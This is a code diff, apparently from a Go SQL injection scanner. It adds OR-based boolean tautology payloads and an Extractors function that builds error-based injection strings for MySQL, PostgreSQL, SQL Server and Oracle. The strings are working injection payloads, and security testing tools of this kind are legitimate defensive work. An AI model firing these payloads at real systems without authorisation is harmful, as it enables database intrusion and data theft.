@@ -53,12 +53,39 @@ func Booleans(prefix string) []Boolean {
 			True:   prefix + " AND " + left + "=" + left + " " + comment,
 			False:  prefix + " AND " + left + "=" + right + " " + comment,
 		})
+		out = append(out, Boolean{
+			Prefix: prefix,
+			True:   prefix + " OR " + left + "=" + left + " " + comment,
+			False:  prefix + " OR " + left + "=" + right + " " + comment,
+		})
 	}
 	return out
 }
 
 func Breakers() []string {
 	return []string{"'", "\"", "')", "' \"", "\\"}
+}
+
+type Extractor struct {
+	Payload  string
+	Database string
+}
+
+func Extractors(prefix, marker string) []Extractor {
+	bodies := []Extractor{
+		{" AND extractvalue(1,concat(0x7e,'" + marker + "'))", "MySQL"},
+		{" AND updatexml(1,concat(0x7e,'" + marker + "'),1)", "MySQL"},
+		{" AND 1=CAST('" + marker + "' AS int)", "PostgreSQL"},
+		{" AND 1=CONVERT(int,'" + marker + "')", "Microsoft SQL Server"},
+		{" AND 1=(SELECT UPPER(XMLType(CHR(60)||'" + marker + "'||CHR(62))) FROM dual)", "Oracle"},
+	}
+	var out []Extractor
+	for _, body := range bodies {
+		for _, comment := range comments() {
+			out = append(out, Extractor{Payload: prefix + body.Payload + " " + comment, Database: body.Database})
+		}
+	}
+	return out
 }
 
 func Times(prefix string, seconds int) []string {
